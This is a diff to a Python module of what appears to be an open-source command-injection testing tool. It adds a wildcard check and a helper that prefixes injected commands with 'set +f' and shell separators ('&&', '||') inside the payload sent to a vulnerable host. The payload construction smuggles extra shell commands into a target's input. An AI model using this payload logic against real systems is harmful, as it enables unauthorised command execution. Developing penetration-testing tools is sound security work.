@@ -13,6 +13,7 @@ the Free Software Foundation, either version 3 of the License, or
 For more see the file 'readme/COPYING' for copying permission.
 """
 
+import re
 from src.utils import settings
 from src.core.controller import checks
 
@@ -146,6 +147,22 @@ def noglob(separator):
     return "[ ]||! set -f||"
   return ""
 
+# Whether the command holds a wildcard, which is for the shell to expand.
+WILDCARD = r"[*?\[]"
+
+"""
+Turn pathname expansion on again for the command alone: it is off for its output, not for a wildcard
+of the command's own. Inside the substitution, so what prints the output keeps it off.
+"""
+def with_globbing(cmd, separator):
+  if not noglob(separator) or not (re.search(WILDCARD, cmd) or settings.TAMPER_SCRIPTS.get(settings.WILDCARD_TAMPER)):
+    return cmd
+  if separator in ("&", "&&"):
+    return "set +f&&" + cmd
+  if separator in ("|", "||"):
+    return "! set +f||" + cmd
+  return "set +f" + separator + cmd
+
 """
 Execute shell commands on vulnerable host.
 """
@@ -203,7 +220,7 @@ def cmd_execution(separator, TAG, cmd):
       payload = (separator + noglob(separator) +
                 checks.print_words(TAG +
                 settings.CMD_SUB_PREFIX + checks.print_marker(TAG) + settings.CMD_SUB_SUFFIX  +
-                checks.substituted_cmd(cmd) + settings.CMD_SUB_SUFFIX +
+                checks.substituted_cmd(with_globbing(cmd, separator)) + settings.CMD_SUB_SUFFIX +
                 settings.CMD_SUB_PREFIX + checks.print_marker(TAG) + settings.CMD_SUB_SUFFIX  + TAG +
                 settings.CMD_SUB_PREFIX + checks.print_marker(TAG) + settings.CMD_SUB_SUFFIX)
                 )
